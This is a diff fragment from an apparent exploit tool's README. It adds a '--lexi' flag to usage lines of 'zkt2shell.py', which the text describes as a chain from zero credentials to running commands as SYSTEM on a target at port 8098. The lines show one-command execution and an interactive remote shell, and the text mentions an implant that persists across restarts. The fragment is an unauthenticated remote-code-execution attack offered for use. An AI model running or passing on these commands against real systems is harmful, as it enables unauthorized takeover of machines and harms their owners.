@@ -60,10 +60,10 @@ still "works". The implant survives service restarts (it is just a file).
 
 ```bash
 # full chain — zero credentials → one command as SYSTEM
-python zkt2shell.py --base https://host:8098 --exec "whoami.exe"
+python zkt2shell.py --base https://host:8098 --exec "whoami.exe" --lexi
 
 # shell
-python zkt2shell.py --base https://host:8098 --shell
+python zkt2shell.py --base https://host:8098 --shell --lexi
 ```
 
 Options worth knowing:
